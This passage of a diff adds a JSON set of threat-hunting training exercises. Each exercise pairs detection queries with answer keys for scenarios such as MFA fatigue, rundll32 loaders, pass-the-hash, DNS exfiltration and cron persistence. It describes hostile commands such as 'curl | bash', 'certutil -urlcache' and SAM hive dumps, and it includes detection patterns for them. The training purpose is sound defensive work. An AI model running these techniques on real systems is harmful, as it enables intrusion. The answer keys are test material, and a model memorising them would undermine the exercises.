@@ -1,0 +1,801 @@
+[
+ {
+  "id": "H01",
+  "title": "A stolen password, used on the mailbox",
+  "att": [
+   "T1110.003",
+   "T1621",
+   "T1564.008",
+   "T1114"
+  ],
+  "tier": 2,
+  "hyp": "If an attacker obtained a valid password this week, they used it against Microsoft 365 from an address we have never seen, and their first actions were in the mailbox (rules, downloads).",
+  "intel": "Spray-then-BEC campaigns against finance teams are the most common cloud intrusion we see: password spray, MFA fatigue, a hiding inbox rule, then payment fraud.",
+  "data": [
+   "SigninLogs",
+   "OfficeActivity",
+   "EmailEvents"
+  ],
+  "steps": [
+   "Which sources failed against many users? (spray shape)",
+   "Did any of those users then succeed from the same IP?",
+   "What did that session do first in Exchange or SharePoint?",
+   "Did the mailbox send anything that looks like payment fraud?"
+  ],
+  "q": [
+   {
+    "k": "user",
+    "label": "Compromised user",
+    "accept": [
+     "s\\.?fouad"
+    ]
+   },
+   {
+    "k": "ip",
+    "label": "Attacker IP",
+    "accept": [
+     "203\\.0\\.113\\.77"
+    ]
+   },
+   {
+    "k": "first",
+    "label": "First action in the mailbox",
+    "accept": [
+     "inbox\\s*rule|new-?inboxrule"
+    ]
+   },
+   {
+    "k": "fraud",
+    "label": "Recipient of the fraud email",
+    "accept": [
+     "accounts@supplier-one\\.example"
+    ]
+   }
+  ],
+  "proof": {
+   "user": "index=azure IPAddress=203.0.113.77 ResultType=0 | table UserPrincipalName",
+   "ip": "index=azure ResultType=50126 | stats dc(UserPrincipalName) as users by IPAddress | where users > 10",
+   "first": "index=o365 ClientIP=203.0.113.77 | sort _time | head 1 | table Operation",
+   "fraud": "index=email SenderFromAddress=s.fouad@corp.example EmailDirection=Outbound Subject=\"*bank*\" | table RecipientEmailAddress"
+  },
+  "kql": {
+   "user": "SigninLogs | where IPAddress == \"203.0.113.77\" and ResultType == \"0\" | project UserPrincipalName",
+   "first": "OfficeActivity | where ClientIP == \"203.0.113.77\" | sort by TimeGenerated asc | take 1",
+   "fraud": "EmailEvents | where SenderFromAddress == \"s.fouad@corp.example\" and EmailDirection == \"Outbound\" and Subject has \"bank\""
+  },
+  "verdict": "Confirmed. s.fouad was sprayed, then pushed MFA until it was approved at 03:52 from 203.0.113.77. Five minutes later a rule named '.' hid payment mails; four finance files were downloaded; at 09:31 the mailbox sent 'Updated bank details' to a supplier. Contain: revoke sessions, reset, remove the rule, warn the supplier and AP, number matching for MFA.",
+  "ar": "الفرضية اتأكدت: spray ← MFA fatigue ← inbox rule ← تنزيل ملفات ← إيميل تغيير حساب بنكي للمورد."
+ },
+ {
+  "id": "H02",
+  "title": "Signed Windows binaries doing unsigned work",
+  "att": [
+   "T1218.011",
+   "T1071.001"
+  ],
+  "tier": 2,
+  "hyp": "If a loader landed this week, a signed Windows binary (rundll32, regsvr32, mshta) is loading code from an odd place and talking to the internet on a timer.",
+  "intel": "Recent phishing waves deliver ISO → LNK → rundll32 DLL. The DLL runs from the mounted drive letter, not from Program Files.",
+  "data": [
+   "Sysmon"
+  ],
+  "steps": [
+   "Which LOLBins made outbound network connections?",
+   "From which host, and how regular are the connections?",
+   "What command line started that process, and what file did it load?",
+   "What started it (parent)?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Infected host",
+    "accept": [
+     "WS-?MKT-?03"
+    ]
+   },
+   {
+    "k": "c2",
+    "label": "C2 IP",
+    "accept": [
+     "198\\.51\\.100\\.144"
+    ]
+   },
+   {
+    "k": "dll",
+    "label": "DLL that was loaded (full path)",
+    "accept": [
+     "D:\\\\?\\\\?files\\\\?\\\\?invoice\\.dll"
+    ]
+   },
+   {
+    "k": "interval",
+    "label": "Beacon interval (minutes)",
+    "accept": [
+     "^\\s*5\\s*(min|minutes|m)?\\s*$"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=sysmon EventID=3 (Image=\"*\\rundll32.exe\" OR Image=\"*\\regsvr32.exe\" OR Image=\"*\\mshta.exe\") | stats count by Computer Image DestinationIp",
+   "c2": "index=sysmon EventID=3 Image=\"*\\rundll32.exe\" | stats count by DestinationIp",
+   "dll": "index=sysmon EventID=1 Image=\"*\\rundll32.exe\" | table CommandLine",
+   "interval": "index=sysmon EventID=3 Image=\"*\\rundll32.exe\" | stats count range(_time) as span | eval gap_min=round(span/(count-1)/60,0)"
+  },
+  "kql": {
+   "host": "Sysmon | where EventID == 3 and Image has_any (\"rundll32.exe\",\"regsvr32.exe\",\"mshta.exe\") | summarize count() by Computer, Image, DestinationIp",
+   "dll": "Sysmon | where EventID == 1 and Image endswith \"rundll32.exe\" | project TimeGenerated, Computer, ParentImage, CommandLine"
+  },
+  "verdict": "Confirmed. WS-MKT-03: explorer → cmd → rundll32 D:\\files\\invoice.dll,DllRegisterServer (the mounted ISO), beaconing to 198.51.100.144:443 every ~5 minutes. Isolate, collect memory, hunt the DLL hash and C2 across the estate.",
+  "ar": "rundll32 بيحمّل DLL من الـ ISO وبيكلم 198.51.100.144 كل ٥ دقايق."
+ },
+ {
+  "id": "H03",
+  "title": "Admin credentials used from a user's laptop",
+  "att": [
+   "T1078.002",
+   "T1021.002",
+   "T1569.002"
+  ],
+  "tier": 3,
+  "hyp": "If an attacker stole admin credentials from a workstation, those credentials will log on to servers over the network from a non-IT workstation and run something there.",
+  "intel": "IT staff who RDP into a user's laptop leave reusable credentials in LSASS until reboot. Attackers who dump LSASS use them within hours.",
+  "data": [
+   "SecurityEvent",
+   "Sysmon"
+  ],
+  "steps": [
+   "Which IT accounts logged on (type 3) to servers from an IP outside the IT range 10.10.5.0/24?",
+   "What happened on that server right after the logon?",
+   "Where could those credentials have come from?",
+   "What runs now as a result?"
+  ],
+  "q": [
+   {
+    "k": "acct",
+    "label": "Admin account abused",
+    "accept": [
+     "a\\.?helmy"
+    ]
+   },
+   {
+    "k": "src",
+    "label": "Source workstation (name or IP)",
+    "accept": [
+     "WS-?MKT-?03|10\\.10\\.3\\.13"
+    ]
+   },
+   {
+    "k": "svc",
+    "label": "Service name installed",
+    "accept": [
+     "svcupd"
+    ]
+   },
+   {
+    "k": "why",
+    "label": "Why were the credentials on that laptop?",
+    "accept": [
+     "support|rdp|remote|logged|logon|helpdesk|10"
+    ]
+   }
+  ],
+  "proof": {
+   "acct": "index=wineventlog EventID=4624 LogonType=3 Account=\"CORP\\a.helmy\" NOT IpAddress=\"10.10.5.*\" | table Account Computer IpAddress WorkstationName",
+   "src": "index=wineventlog EventID=4624 Account=\"CORP\\a.helmy\" Computer=SRV-FILE-01 | table IpAddress WorkstationName",
+   "svc": "index=wineventlog EventID=7045 Computer=SRV-FILE-01 | table ServiceName",
+   "why": "index=wineventlog EventID=4624 Computer=WS-MKT-03 Account=\"CORP\\a.helmy\" | table TimeGenerated LogonType WorkstationName"
+  },
+  "kql": {
+   "acct": "SecurityEvent | where EventID == 4624 and LogonType == 3 and Account in (\"CORP\\\\a.helmy\",\"CORP\\\\y.salem\",\"CORP\\\\h.wahba\") and not(ipv4_is_in_range(IpAddress, \"10.10.5.0/24\")) | project TimeGenerated, Computer, Account, IpAddress, WorkstationName"
+  },
+  "verdict": "Confirmed. a.helmy RDP'd into WS-MKT-03 on day 1 (logon type 10) to help the user. On day 2 the implant read LSASS at 10:05 and at 10:40 a.helmy logged on to SRV-FILE-01 from WS-MKT-03, installed 'svcupd' and started C:\\Windows\\Temp\\upd.exe. Reset a.helmy and every account that touched WS-MKT-03; use LAPS/PAW so admins do not log on to user devices.",
+  "ar": "a.helmy دخل على لابتوب m.adel يساعده، والـ implant سرق الـ credentials واستخدمها على SRV-FILE-01."
+ },
+ {
+  "id": "H04",
+  "title": "Persistence anywhere",
+  "att": [
+   "T1543.003",
+   "T1053.005",
+   "T1547.001",
+   "T1053.003"
+  ],
+  "tier": 3,
+  "hyp": "If any host is compromised, the attacker added a way back: a service, a scheduled task, a Run key or a cron job that runs something from a writable or remote location.",
+  "intel": "Persistence is the most reliable artefact of an intrusion: it has to survive a reboot, so it has to be written somewhere.",
+  "data": [
+   "SecurityEvent",
+   "Sysmon",
+   "LinuxAuth"
+  ],
+  "steps": [
+   "New services (7045) with odd paths",
+   "New scheduled tasks (4698)",
+   "Run keys that start script hosts (Sysmon 13)",
+   "Cron jobs that download and execute"
+  ],
+  "q": [
+   {
+    "k": "hosts",
+    "label": "Hosts with persistence (comma-separated)",
+    "accept": [
+     "(?=.*SRV-?FILE-?01)(?=.*WS-?FIN-?02)(?=.*LNX-?WEB-?02)(?=.*WS-?OPS-?02)"
+    ]
+   },
+   {
+    "k": "count",
+    "label": "How many persistence items in total?",
+    "accept": [
+     "^\\s*5\\s*$"
+    ],
+    "rows": true
+   },
+   {
+    "k": "task",
+    "label": "Name of one malicious scheduled task",
+    "accept": [
+     "UpdateCheck|SyncCheck"
+    ]
+   }
+  ],
+  "proof": {
+   "hosts": "(index=wineventlog ((EventID=7045 ServiceFileName=\"*Temp*\") OR EventID=4698)) OR (index=sysmon EventID=13 TargetObject=\"*\\CurrentVersion\\Run\\*\") OR (index=linux ProcessName=CRON SyslogMessage=\"*curl*\") | stats count by Computer",
+   "count": "(index=wineventlog ((EventID=7045 ServiceFileName=\"*Temp*\") OR EventID=4698)) OR (index=sysmon EventID=13 TargetObject=\"*\\CurrentVersion\\Run\\*\") OR (index=linux ProcessName=CRON SyslogMessage=\"*curl*\") | eval item=coalesce(ServiceName, TaskName, TargetObject, SyslogMessage) | stats count by Computer item",
+   "task": "index=wineventlog EventID=4698 | table TaskName",
+   "cron": "index=linux ProcessName=CRON SyslogMessage=\"*curl*\" | dedup Computer | table Computer"
+  },
+  "kql": {
+   "hosts_win": "union SecurityEvent, Sysmon | where (EventID == 7045 and ServiceFileName contains \"Temp\") or EventID == 4698 or (EventID == 13 and TargetObject contains @\"\\CurrentVersion\\Run\\\") | project TimeGenerated, Computer, EventID, ServiceName, TaskName, TargetObject"
+  },
+  "verdict": "Five: service svcupd and task \\Microsoft\\Windows\\UpdateCheck on SRV-FILE-01 (both run C:\\Windows\\Temp\\upd.exe), Run key 'OneDriveSync' on WS-FIN-02 (PowerShell reading a script from AppData), root cron on LNX-WEB-02 (curl | bash every 30 minutes), and task \\Microsoft\\Windows\\SyncCheck on WS-OPS-02 (runs C:\\ProgramData\\syncsvc\\syncsvc.exe, see hunt H11). Remove them all in the same change window, or the attacker uses the one you missed.",
+  "ar": "٥ طرق رجوع على ٤ أجهزة؛ لازم تشيلهم كلهم مرة واحدة."
+ },
+ {
+  "id": "H05",
+  "title": "Data leaving through side doors",
+  "att": [
+   "T1048.003",
+   "T1567.002"
+  ],
+  "tier": 2,
+  "hyp": "If data is being stolen this week, it leaves through a channel nobody watches closely: DNS, or an upload to a file-sharing site outside the approved list.",
+  "intel": "Insider exfil spikes in the two weeks after a resignation. Tooling exfil favours DNS where egress is filtered.",
+  "data": [
+   "Sysmon",
+   "Proxy"
+  ],
+  "steps": [
+   "Hosts with many long, unique DNS names to one parent domain",
+   "Users uploading over 1 GB to file-sharing sites",
+   "Is the destination on the approved list (agency-share is approved)?",
+   "When did it happen?"
+  ],
+  "q": [
+   {
+    "k": "dns",
+    "label": "Host tunnelling over DNS",
+    "accept": [
+     "WS-?ENG-?11"
+    ]
+   },
+   {
+    "k": "user",
+    "label": "User uploading to an unapproved site",
+    "accept": [
+     "n\\.?fathy"
+    ]
+   },
+   {
+    "k": "site",
+    "label": "Unapproved site",
+    "accept": [
+     "sendbig"
+    ]
+   }
+  ],
+  "proof": {
+   "dns": "index=sysmon EventID=22 QueryName=\"*.exfil-cdn.example\" | stats count by Computer",
+   "user": "index=proxy category=\"File Sharing\" | stats sum(bytes_out) as up by user domain | where up > 1000000000",
+   "site": "index=proxy user=n.fathy method=POST | stats count by domain"
+  },
+  "kql": {
+   "user": "Proxy | where category == \"File Sharing\" | summarize Up=sum(bytes_out) by user, domain | where Up > 1000000000"
+  },
+  "verdict": "Two channels. WS-ENG-11 (o.kamal) ran svchelper.exe from Temp, sending C:\\src\\core-api.zip over DNS to t1.exfil-cdn.example (440 queries in 40 minutes). n.fathy (resigned, HR) pushed 2.1 GB to files.sendbig.example at 22:10. Escalate both: the first to IR, the second to HR/Legal with evidence preserved.",
+  "ar": "تسريب من طريقين: DNS tunnel من WS-ENG-11، و upload ٢ جيجا من n.fathy لموقع مش معتمد."
+ },
+ {
+  "id": "H06",
+  "title": "A cloud key outside its pipeline",
+  "att": [
+   "T1078.004",
+   "T1530",
+   "T1562.008"
+  ],
+  "tier": 3,
+  "hyp": "If a long-lived AWS access key leaked (e.g. from a repo), it is used from an IP that is not our NAT, with a different client, starting with discovery calls.",
+  "intel": "Leaked keys are tried within minutes of exposure. The first calls are almost always GetCallerIdentity and ListBuckets.",
+  "data": [
+   "CloudTrail"
+  ],
+  "steps": [
+   "Which identities made calls from outside 192.0.2.0/24?",
+   "What did they call first, and what failed?",
+   "Which data did they read?",
+   "Did they change any resource?"
+  ],
+  "q": [
+   {
+    "k": "key",
+    "label": "Identity (user name) of the key",
+    "accept": [
+     "ci-?deployer"
+    ]
+   },
+   {
+    "k": "ip",
+    "label": "Source IP",
+    "accept": [
+     "203\\.0\\.113\\.91"
+    ]
+   },
+   {
+    "k": "bucket",
+    "label": "Bucket read and exposed",
+    "accept": [
+     "corp-payroll-archive"
+    ]
+   },
+   {
+    "k": "change",
+    "label": "The change they made",
+    "accept": [
+     "putbucketpolicy|bucket\\s*policy|public"
+    ]
+   }
+  ],
+  "proof": {
+   "key": "index=aws NOT sourceIPAddress=\"192.0.2.*\" | stats count by userIdentity_arn",
+   "ip": "index=aws NOT sourceIPAddress=\"192.0.2.*\" | stats count by sourceIPAddress",
+   "bucket": "index=aws eventName=GetObject NOT sourceIPAddress=\"192.0.2.*\" | stats count by bucketName",
+   "change": "index=aws NOT sourceIPAddress=\"192.0.2.*\" eventName=Put* | table eventName"
+  },
+  "kql": {
+   "key": "CloudTrail | where not(ipv4_is_in_range(sourceIPAddress, \"192.0.2.0/24\")) | summarize Calls=count(), Events=make_set(eventName) by userIdentity_arn, sourceIPAddress, userAgent"
+  },
+  "verdict": "Confirmed. ci-deployer's key was used from 203.0.113.91 with aws-cli: discovery, failed attempts to stop CloudTrail, 60 payroll downloads, then a public bucket policy on corp-payroll-archive. Disable the key, revert the policy, block public access, rotate CI to OIDC short-lived credentials, notify Legal (personal data).",
+  "ar": "مفتاح الـ CI اتسرب واتستخدم يقرا ملفات المرتبات ويخلي الـ bucket public."
+ },
+ {
+  "id": "H07",
+  "title": "Impossible travel: how many are real?",
+  "att": [
+   "T1078.004"
+  ],
+  "tier": 1,
+  "clean": true,
+  "hyp": "If impossible-travel alerts mean compromise, every user with successful sign-ins from two countries this week is compromised.",
+  "intel": "Impossible-travel rules have one of the highest false-positive rates in any SOC: VPNs, travel, mobile carriers and cloud proxies all trigger them.",
+  "data": [
+   "SigninLogs"
+  ],
+  "steps": [
+   "Users with successful sign-ins from more than one country",
+   "For each: device, client, compliance, MFA",
+   "What happened right before (failures? spray?)",
+   "Decide: which are travel, which are compromise?"
+  ],
+  "q": [
+   {
+    "k": "n",
+    "label": "Users with successful sign-ins from 2+ countries",
+    "accept": [
+     "^\\s*2\\s*$"
+    ],
+    "rows": true
+   },
+   {
+    "k": "legit",
+    "label": "Which of them is legitimate travel?",
+    "accept": [
+     "k\\.?nabil"
+    ]
+   },
+   {
+    "k": "others",
+    "label": "Is any user compromised besides the one already found in H01? (yes/no)",
+    "accept": [
+     "^\\s*no\\b"
+    ]
+   }
+  ],
+  "proof": {
+   "n": "index=azure ResultType=0 | stats dc(Location) as c values(Location) as l by UserPrincipalName | where c > 1",
+   "legit": "index=azure ResultType=0 Location=DE | table UserPrincipalName DeviceOS IsCompliant",
+   "others_ctx": "index=azure ResultType=0 Location!=EG | stats count by UserPrincipalName"
+  },
+  "kql": {
+   "n": "SigninLogs | where ResultType == \"0\" | summarize Countries=dcount(Location), L=make_set(Location) by UserPrincipalName | where Countries > 1"
+  },
+  "verdict": "The hypothesis is mostly false. Two users qualify: s.fouad (the H01 attack) and k.nabil, whose Berlin sign-ins use his usual compliant Windows laptop, Chrome and MFA. The 30 other sprayed users only failed. Outcome: one known incident, one false positive, and a tuning idea: suppress travel when the device is compliant and known.",
+  "ar": "فرضية الـ impossible travel طلعت غلط في معظمها: k.nabil مسافر فعلًا بجهازه."
+ },
+ {
+  "id": "H08",
+  "title": "The 6 AM encoded PowerShell",
+  "att": [
+   "T1059.001"
+  ],
+  "tier": 1,
+  "clean": true,
+  "hyp": "If encoded PowerShell is malicious, the burst of encoded PowerShell every morning on every workstation is an attack.",
+  "intel": "Encoded commands are used by attackers to hide intent, and by management tools to pass scripts safely. Same technique, different owner.",
+  "data": [
+   "Sysmon"
+  ],
+  "steps": [
+   "When does it run, and on how many hosts?",
+   "What is the parent process and the user?",
+   "Decode one command: what does it do?",
+   "Is there any encoded PowerShell that does NOT match that pattern?"
+  ],
+  "q": [
+   {
+    "k": "parent",
+    "label": "Parent process of the morning runs",
+    "accept": [
+     "ccmexec"
+    ]
+   },
+   {
+    "k": "what",
+    "label": "What does the decoded command do?",
+    "accept": [
+     "Get-CimInstance|Win32_OperatingSystem|LastBootUpTime|boot"
+    ]
+   },
+   {
+    "k": "odd",
+    "label": "The one host that does not fit the pattern",
+    "accept": [
+     "WS-?FIN-?02"
+    ]
+   }
+  ],
+  "proof": {
+   "parent": "index=sysmon EventID=1 CommandLine=\"*-EncodedCommand*\" | stats dc(Computer) as hosts count by ParentImage User",
+   "what_ctx": "index=sysmon EventID=1 ParentImage=\"*CcmExec.exe\" | head 1 | table CommandLine",
+   "odd": "index=sysmon EventID=1 Image=\"*powershell.exe\" CommandLine=\"* -enc*\" NOT ParentImage=\"*CcmExec.exe\" | table Computer"
+  },
+  "kql": {
+   "what": "Sysmon | where EventID == 1 and ParentImage endswith \"CcmExec.exe\" | take 1 | extend Decoded = base64_decode_tostring(extract(@\"-EncodedCommand (\\S+)\", 1, CommandLine)) | project Decoded"
+  },
+  "verdict": "The morning burst is benign: CcmExec.exe (SCCM) as SYSTEM on every workstation between 06:00 and 06:20, decoding to Get-CimInstance Win32_OperatingSystem (an inventory of last boot time). Document it, tune the rule by exact parent path, and note the one real outlier: WS-FIN-02, Word → PowerShell, already a case.",
+  "ar": "الـ PowerShell المشفر الصبح من SCCM وسليم؛ الحالة الوحيدة الغريبة هي WS-FIN-02."
+ },
+ {
+  "id": "H09",
+  "title": "Privilege at 2 AM",
+  "att": [
+   "T1136.002",
+   "T1098",
+   "T1021.001"
+  ],
+  "tier": 2,
+  "hyp": "If an insider or an attacker escalated privileges, it happened outside working hours, by an IT account, through RDP to a domain controller.",
+  "intel": "Attackers who reach Domain Admin create a 'service-looking' account for persistence and add it to privileged groups.",
+  "data": [
+   "SecurityEvent"
+  ],
+  "steps": [
+   "Interactive or RDP logons to DCs outside 06:00–19:00",
+   "Account management events on DCs at those hours",
+   "Who did it, from where?",
+   "What group did the new account join?"
+  ],
+  "q": [
+   {
+    "k": "who",
+    "label": "Account that made the change",
+    "accept": [
+     "h\\.?wahba"
+    ]
+   },
+   {
+    "k": "from",
+    "label": "Source workstation",
+    "accept": [
+     "WS-?IT-?03|10\\.10\\.5\\.13"
+    ]
+   },
+   {
+    "k": "new",
+    "label": "Account created",
+    "accept": [
+     "svc_?sql2"
+    ]
+   },
+   {
+    "k": "grp",
+    "label": "Group it joined",
+    "accept": [
+     "domain\\s*admins"
+    ]
+   }
+  ],
+  "proof": {
+   "who": "index=wineventlog Computer=DC-* EventID=4720 date_hour<6 | table Account",
+   "from": "index=wineventlog Computer=DC-01 EventID=4624 LogonType=10 | table WorkstationName IpAddress",
+   "new": "index=wineventlog EventID=4720 date_hour<6 | table TargetUserName",
+   "grp": "index=wineventlog EventID=4728 TargetUserName=svc_sql2 | table TargetGroup"
+  },
+  "kql": {
+   "who": "SecurityEvent | where Computer startswith \"DC-\" and EventID in (4624, 4720, 4728) and hourofday(TimeGenerated) < 6 | project TimeGenerated, EventID, Account, TargetUserName, TargetGroup, LogonType, WorkstationName"
+  },
+  "verdict": "Suspicious, needs the person. h.wahba RDP'd to DC-01 from WS-IT-03 at 02:10, created svc_sql2 at 02:14 and put it in Domain Admins 25 seconds later. No change ticket. Disable svc_sql2, ask h.wahba's manager whether this was planned, and check WS-IT-03 for compromise before trusting the answer.",
+  "ar": "h.wahba عمل حساب svc_sql2 ودخّله Domain Admins الساعة ٢ بالليل من غير ticket."
+ },
+ {
+  "id": "H10",
+  "title": "Were the web servers breached?",
+  "att": [
+   "T1190",
+   "T1110.001",
+   "T1053.003"
+  ],
+  "tier": 2,
+  "hyp": "If our internet-facing servers were breached, there is a successful attack in the web logs or in SSH logs, followed by changes on the host.",
+  "intel": "Internet-facing servers see constant attempts. The question is never 'were we attacked' but 'did one succeed'.",
+  "data": [
+   "WebAccess",
+   "LinuxAuth"
+  ],
+  "steps": [
+   "Web: which attempts got a 200 with an unusual response size?",
+   "SSH: which source failed many times and then succeeded?",
+   "What did they do after getting in?",
+   "Which server is clean?"
+  ],
+  "q": [
+   {
+    "k": "web",
+    "label": "Server with data leaked through the website",
+    "accept": [
+     "LNX-?WEB-?01"
+    ]
+   },
+   {
+    "k": "ssh",
+    "label": "Server taken over through SSH",
+    "accept": [
+     "LNX-?WEB-?02"
+    ]
+   },
+   {
+    "k": "persist",
+    "label": "Persistence on the SSH server",
+    "accept": [
+     "cron|crontab"
+    ]
+   }
+  ],
+  "proof": {
+   "web": "index=web status=200 bytes>20000 | table Computer clientip uri",
+   "ssh": "index=linux Action=accepted SyslogMessage=\"Accepted password*\" | table Computer SrcIp User",
+   "persist": "index=linux ProcessName=CRON SyslogMessage=\"*curl*\" | dedup Computer | table Computer ProcessName SyslogMessage"
+  },
+  "kql": {
+   "web": "WebAccess | summarize MaxBytes=max(bytes), Hits=count() by Computer, clientip | where MaxBytes > 20000"
+  },
+  "verdict": "Both servers had a successful attack. LNX-WEB-01: sqlmap dumped the users table (48 KB response). LNX-WEB-02: 209 SSH failures then a password login as deploy, sudo, and a root cron that runs a remote script every 30 minutes. The Nikto scan and the internal scanner's failures were attempts only.",
+  "ar": "السيرفرين اتخرقوا: واحد SQL injection والتاني SSH brute force وبعدها cron."
+ },
+ {
+  "id": "H11",
+  "title": "Long tail + a steady heartbeat",
+  "att": [
+   "T1071.001",
+   "T1053.005",
+   "T1105"
+  ],
+  "tier": 2,
+  "hyp": "If a loader is calling home, one rare destination is contacted by a single user at a steady interval with small, fixed-size requests, and something on the host keeps restarting it.",
+  "intel": "Logistics-ISAC (B2): a loader hitting freight firms POSTs ~600 bytes to a look-alike CDN domain every five minutes and survives reboots with a scheduled task under \\Microsoft\\Windows\\.",
+  "data": [
+   "Proxy",
+   "Sysmon",
+   "SecurityEvent"
+  ],
+  "steps": [
+   "Long tail: which domains are contacted by only one user, but very often?",
+   "Who is that user and host?",
+   "How regular is it? Work out the interval.",
+   "Which process makes the connection, and what starts it after a reboot?"
+  ],
+  "q": [
+   {
+    "k": "domain",
+    "label": "Rare, chatty domain",
+    "accept": [
+     "cdn-sync-check\\.example"
+    ]
+   },
+   {
+    "k": "host",
+    "label": "Host IP (or name)",
+    "accept": [
+     "10\\.10\\.8\\.12|WS-?OPS-?02"
+    ]
+   },
+   {
+    "k": "interval",
+    "label": "Beacon interval (minutes)",
+    "accept": [
+     "^\\s*5\\s*(min|minutes|m)?\\s*$"
+    ]
+   },
+   {
+    "k": "proc",
+    "label": "Process making the connection",
+    "accept": [
+     "syncsvc(\\.exe)?"
+    ]
+   },
+   {
+    "k": "task",
+    "label": "Scheduled task that starts it",
+    "accept": [
+     "SyncCheck"
+    ]
+   }
+  ],
+  "proof": {
+   "domain": "index=proxy | stats dc(user) as users count by domain | where users < 2 | where count > 100",
+   "host": "index=proxy domain=cdn-sync-check.example | stats count by src_ip user",
+   "interval": "index=proxy domain=cdn-sync-check.example | stats count range(_time) as span | eval gap_min=round(span/(count-1)/60,0)",
+   "proc": "index=sysmon EventID=3 DestinationIp=198.51.100.73 | stats count by Computer Image",
+   "task": "index=wineventlog EventID=4698 Computer=WS-OPS-02 | table TaskName TaskCommand"
+  },
+  "kql": {
+   "domain": "Proxy | summarize users=dcount(user), hits=count() by domain | where users < 2 and hits > 100",
+   "proc": "Sysmon | where EventID == 3 and DestinationIp == \"198.51.100.73\" | summarize count() by Computer, Image"
+  },
+  "verdict": "Confirmed. Only w.naguib's WS-OPS-02 (10.10.8.12) talks to cdn-sync-check.example: about 600-byte POSTs every ~5 minutes since day 1 09:46. The caller is C:\\ProgramData\\syncsvc\\syncsvc.exe (unsigned, dropped by certutil), started by the task \\Microsoft\\Windows\\SyncCheck as SYSTEM. The OS telemetry domain also beacons every 15 minutes, but from 30 users with a vendor user agent: that is the benign look-alike. Isolate WS-OPS-02, remove the task, block the domain and 198.51.100.73, hunt the hash.",
+  "ar": "دومين نادر بيكلمه مستخدم واحد كل ٥ دقايق بنفس الحجم = beacon من syncsvc.exe اللي بتشغله مهمة SyncCheck. الـ telemetry بتاع الـ OS شبهه بس من ٣٠ مستخدم: طبيعي."
+ },
+ {
+  "id": "H12",
+  "title": "Hives copied, hashes reused",
+  "att": [
+   "T1003.002",
+   "T1550.002",
+   "T1021.002"
+  ],
+  "tier": 3,
+  "hyp": "If someone dumped local password hashes, reg.exe saved the SAM and SYSTEM hives, and the same local Administrator hash was then used over the network (NTLM, logon type 3) from that workstation to several servers.",
+  "intel": "Pass-the-hash spreads fastest where every server shares one local Administrator password. Look for logon type 9 (new credentials) on the source and type 3 logons with a local account on targets.",
+  "data": [
+   "Sysmon",
+   "SecurityEvent"
+  ],
+  "steps": [
+   "Which host ran reg.exe save on SAM/SYSTEM?",
+   "Did that host show a logon type 9 soon after?",
+   "Which account logged on to servers from that host, and how many servers?",
+   "Is the backup account's night logon the same pattern? Why not?"
+  ],
+  "q": [
+   {
+    "k": "src",
+    "label": "Host where the hives were saved",
+    "accept": [
+     "WS-?LEG-?02"
+    ]
+   },
+   {
+    "k": "acct",
+    "label": "Account reused on the servers",
+    "accept": [
+     "administrator"
+    ]
+   },
+   {
+    "k": "n",
+    "label": "How many servers were reached?",
+    "accept": [
+     "^\\s*3\\s*$"
+    ]
+   },
+   {
+    "k": "t9",
+    "label": "Logon type on the source that shows injected credentials",
+    "accept": [
+     "^\\s*9\\s*$"
+    ]
+   },
+   {
+    "k": "benign",
+    "label": "Account whose server logons are normal",
+    "accept": [
+     "svc_?backup"
+    ]
+   }
+  ],
+  "proof": {
+   "src": "index=sysmon EventID=1 Image=\"*\\reg.exe\" CommandLine=\"*save*\" | table Computer User CommandLine",
+   "acct": "index=wineventlog EventID=4624 LogonType=3 TargetUserName=Administrator | table Computer TargetUserName WorkstationName",
+   "n": "index=wineventlog EventID=4624 LogonType=3 TargetUserName=Administrator | stats dc(Computer) as servers",
+   "t9": "index=wineventlog EventID=4624 Computer=WS-LEG-02 LogonType=9 | table Computer TargetUserName LogonType",
+   "benign": "index=wineventlog EventID=4624 LogonType=3 WorkstationName=SRV-BKP-01 | stats count by TargetUserName"
+  },
+  "kql": {
+   "acct": "SecurityEvent | where EventID == 4624 and LogonType == 3 and TargetUserName == \"Administrator\" | project TimeGenerated, Computer, TargetUserName, WorkstationName, IpAddress"
+  },
+  "verdict": "Confirmed. At day 2 01:41 i.mahrous's session on WS-LEG-02 saved HKLM\\SAM and HKLM\\SYSTEM to C:\\Users\\Public. At 01:52 a logon type 9 appeared on WS-LEG-02, and within two minutes the local Administrator account logged on over the network to SRV-FILE-01, SRV-APP-01 and SRV-BKP-01. svc_backup's 22:00 logons come from the backup server with its own account every night: normal. Contain WS-LEG-02, rotate all local Administrator passwords (LAPS), reset i.mahrous, review the three servers.",
+  "ar": "reg save للـ SAM وSYSTEM، بعدها logon نوع 9 على نفس الجهاز، وAdministrator المحلي دخل ٣ سيرفرات بالـ NTLM = pass-the-hash. حل دائم: LAPS."
+ },
+ {
+  "id": "H13",
+  "title": "Intel says: certutil is downloading",
+  "att": [
+   "T1105",
+   "T1136.001",
+   "T1204.002"
+  ],
+  "tier": 1,
+  "hyp": "If the actor in this week's advisory reached us, certutil.exe was used with -urlcache to fetch a file over HTTP, the file was run, and a local account was created soon after.",
+  "intel": "Advisory (TLP:GREEN): an actor targeting finance staff uses certutil -urlcache -split -f to pull a payload disguised as .txt, then creates a local user ending in $ to blend in.",
+  "data": [
+   "Sysmon",
+   "Proxy",
+   "SecurityEvent"
+  ],
+  "steps": [
+   "Every certutil process: which ones download (urlcache) and which only hash files?",
+   "From where was the file fetched?",
+   "Did the downloaded file run?",
+   "Was a local account created afterwards?"
+  ],
+  "q": [
+   {
+    "k": "host",
+    "label": "Host where certutil downloaded a file",
+    "accept": [
+     "WS-?FIN-?04"
+    ]
+   },
+   {
+    "k": "src",
+    "label": "Download source (IP)",
+    "accept": [
+     "203\\.0\\.113\\.94"
+    ]
+   },
+   {
+    "k": "acct",
+    "label": "Account created afterwards",
+    "accept": [
+     "support\\$"
+    ]
+   },
+   {
+    "k": "benign",
+    "label": "Host where certutil use was benign",
+    "accept": [
+     "WS-?IT-?02"
+    ]
+   }
+  ],
+  "proof": {
+   "host": "index=sysmon EventID=1 Image=\"*\\certutil.exe\" CommandLine=\"*urlcache*\" | table Computer User CommandLine",
+   "src": "index=proxy user_agent=\"CertUtil*\" | table src_ip url bytes_in",
+   "acct": "index=wineventlog EventID=4720 Computer=WS-FIN-04 | table TargetUserName Account",
+   "benign": "index=sysmon EventID=1 Image=\"*\\certutil.exe\" | stats count by Computer CommandLine"
+  },
+  "kql": {
+   "host": "Sysmon | where EventID == 1 and Image endswith \"certutil.exe\" | project TimeGenerated, Computer, User, CommandLine"
+  },
